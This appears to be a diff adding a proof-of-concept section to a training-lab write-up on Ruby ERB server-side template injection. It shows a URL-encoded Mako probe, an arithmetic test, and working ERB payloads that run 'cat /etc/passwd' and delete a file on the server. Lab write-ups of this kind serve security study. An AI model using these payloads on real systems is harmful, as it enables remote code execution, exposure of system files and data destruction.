@@ -18,6 +18,68 @@ By submitting ERB directives, the attacker executes Ruby system calls.
 6. Send the request and verify execution.
 
 ## <span style="color:#2b6cb0;">Proof of Concept</span>
+The first post returns an error:
+
+
+
+![img](images/Lab_07_SSTI_Basic/2.png)
+
+
+This is generated with a GET request which controls the displayed message:
+
+
+
+![img](images/Lab_07_SSTI_Basic/3.png)
+
+
+I tried to send the URL-encoded version of this payload from the examples:
+
+```
+<%
+                import os
+                x=os.popen('id').read()
+                %>
+                ${x}
+```
+
+```
+GET /?message=%3c%25%0a%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%69%6d%70%6f%72%74%20%6f%73%0a%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%78%3d%6f%73%2e%70%6f%70%65%6e%28%27%69%64%27%29%2e%72%65%61%64%28%29%0a%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%25%3e%0a%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%24%7b%78%7d
+```
+
+And generated the following error:
+
+
+
+![img](images/Lab_07_SSTI_Basic/4.png)
+
+
+We can find information about SSTI in Erb in this [Trustedsec blog](https://www.trustedsec.com/blog/rubyerb-template-injection/):
+
+```
+GET /?message=<%=+4*4+%>
+```
+
+
+
+![img](images/Lab_07_SSTI_Basic/5.png)
+
+
+It is possible to execute code with a payload like this:
+
+```
+GET /?message=<%=+system('cat+/etc/passwd')+%>
+
+GET /?message=<%=+system('rm+/home/carlos/morale.txt')+%>
+```
+
+
+
+
+
+
+
+![img](images/Lab_07_SSTI_Basic/6.png)
+![img](images/Lab_07_SSTI_Basic/7.png)
 
 
 ## <span style="color:#2b6cb0;">Impact</span>
